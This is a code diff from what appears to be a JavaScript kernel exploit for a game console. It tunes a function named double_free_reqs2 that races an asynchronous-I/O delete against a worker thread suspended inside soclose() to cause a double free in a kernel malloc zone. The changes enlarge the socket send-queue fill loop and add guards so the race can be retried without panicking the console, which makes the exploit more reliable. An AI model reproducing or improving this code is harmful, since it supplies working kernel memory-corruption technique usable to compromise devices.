@@ -725,12 +725,11 @@ async function double_free_reqs2() {
     let fill_bytes = 0;
     let fill_errno = 0;
 
-    // Keep the total well below SO_SNDBUF (0x8000) and send in small chunks.
-    // A blocking sosend() only sleeps once the socket send buffer is full, so
-    // staying under it keeps every call non-blocking even if this firmware
-    // ignores MSG_DONTWAIT. 4 KB of unacked bytes is already more than the
-    // peer's receive window, which is all soclose() needs to park on.
-    for (let n = 0; n < 8; n++) {
+    // Fill the client send queue until it genuinely refuses more data. 8 KB
+    // was far under SO_SNDBUF, so loopback ACKed everything and soclose()
+    // returned immediately, letting the worker finish before we could suspend
+    // it inside the syscall. Sending until EAGAIN parks the worker in soclose.
+    for (let n = 0; n < 512; n++) {
       const written = fn.sendto.invoke(client_sock, fillbuf, 0x400, MSG_DONTWAIT, 0, 0);
 
       if (written <= 0n) {
@@ -864,66 +863,84 @@ async function double_free_reqs2() {
     // return ESRCH and the extra delete would be unsafe.
     if (suspended) {
       try {
-        if (verbose) {
-          logger.debug('poll: enter');
-          logger.sync('mark poll-pre');
-        }
-
-        fn.aio_multi_poll.invoke(which_id_addr, 1, poll_out.buffer.data());
-
-        const poll_err = poll_out[0] >>> 0;
-        logger.debug(`poll_err: 0x${poll_err.toString(16)}`);
-
-        if (verbose) {
-          logger.sync(`mark poll-post 0x${poll_err.toString(16)}`);
-        }
-
-        const info_addr = mem.alloc(TCP_INFO_SIZE);
-
-        const info_size_addr = mem.alloc(4);
-        arw.view(info_size_addr).setInt32(0, TCP_INFO_SIZE, true);
-
-        if (verbose) {
-          logger.sync('mark gso-pre');
-        }
-
-        if (fn.getsockopt.invoke(connected_sock, IPPROTO_TCP, TCP_INFO, info_addr, info_size_addr) === -1) {
-          throw new SyscallError(`Unable to get socket option for fd ${connected_sock} !!`);
-        }
-
-        const tcp_state = arw.view(info_addr).getInt8(0);
-        logger.debug(`tcp_state: ${tcp_state}`);
-
-        if (verbose) {
-          logger.sync(`mark gso-post ${tcp_state}`);
-        }
-
-        mem.free(info_addr);
-        mem.free(info_size_addr);
-
         // The worker writes race_out[1] only after aio_multi_delete() returns.
         // While it is still 0xffffffff the worker is parked inside soclose()
         // with the request already unlinked but its slot still live, which is
         // exactly the window the second delete needs.
+        //
+        // If it is no longer 0xffffffff the worker already returned and the
+        // kernel has set obj->ao_entries[req_idx] = NULL. Polling that id
+        // dereferences NULL and panics the console, so never poll in that
+        // case. Just resume and let the loop retry with a fresh request.
         const worker_inside = race_out[1] === 0xffffffff;
-        logger.debug(`worker inside delete: ${worker_inside}`);
 
-        if (worker_inside || (poll_err !== SCE_KERNEL_ERROR_ESRCH && tcp_state !== TCPS_ESTABLISHED)) {
-          // PANIC: double free on the 0x80 malloc zone. important kernel
-          // data may alias
+        if (verbose) {
+          logger.debug(`worker inside delete: ${worker_inside} (0x${(race_out[1] >>> 0).toString(16)})`);
+          logger.sync(`mark worker-state ${worker_inside ? 'inside' : 'done'} 0x${(race_out[1] >>> 0).toString(16)}`);
+        }
+
+        if (!worker_inside) {
           if (verbose) {
-            logger.debug('main delete: enter');
-            logger.sync('mark main-delete-enter');
+            logger.debug('worker already finished delete; skipping poll');
+          }
+        } else {
+          if (verbose) {
+            logger.debug('poll: enter');
+            logger.sync('mark poll-pre');
           }
 
-          fn.aio_multi_delete.invoke(which_id_addr, 1, race_out_addr);
+          fn.aio_multi_poll.invoke(which_id_addr, 1, poll_out.buffer.data());
+
+          const poll_err = poll_out[0] >>> 0;
+          logger.debug(`poll_err: 0x${poll_err.toString(16)}`);
 
           if (verbose) {
-            logger.debug('main delete: returned');
-            logger.sync('mark main-delete-returned');
+            logger.sync(`mark poll-post 0x${poll_err.toString(16)}`);
           }
 
-          won_race_this = true;
+          const info_addr = mem.alloc(TCP_INFO_SIZE);
+
+          const info_size_addr = mem.alloc(4);
+          arw.view(info_size_addr).setInt32(0, TCP_INFO_SIZE, true);
+
+          if (verbose) {
+            logger.sync('mark gso-pre');
+          }
+
+          if (fn.getsockopt.invoke(connected_sock, IPPROTO_TCP, TCP_INFO, info_addr, info_size_addr) === -1) {
+            throw new SyscallError(`Unable to get socket option for fd ${connected_sock} !!`);
+          }
+
+          const tcp_state = arw.view(info_addr).getInt8(0);
+          logger.debug(`tcp_state: ${tcp_state}`);
+
+          if (verbose) {
+            logger.sync(`mark gso-post ${tcp_state}`);
+          }
+
+          mem.free(info_addr);
+          mem.free(info_size_addr);
+
+          // Only take the second delete when the worker is still parked in
+          // soclose() and the peer has observed the close (state left
+          // ESTABLISHED). Otherwise we would be freeing a live request.
+          if (poll_err !== SCE_KERNEL_ERROR_ESRCH && tcp_state !== TCPS_ESTABLISHED) {
+            // PANIC: double free on the 0x80 malloc zone. important kernel
+            // data may alias
+            if (verbose) {
+              logger.debug('main delete: enter');
+              logger.sync('mark main-delete-enter');
+            }
+
+            fn.aio_multi_delete.invoke(which_id_addr, 1, race_out_addr);
+
+            if (verbose) {
+              logger.debug('main delete: returned');
+              logger.sync('mark main-delete-returned');
+            }
+
+            won_race_this = true;
+          }
         }
       } finally {
         if (wtid > 0 && fn.thr_resume_ucontext !== undefined) {
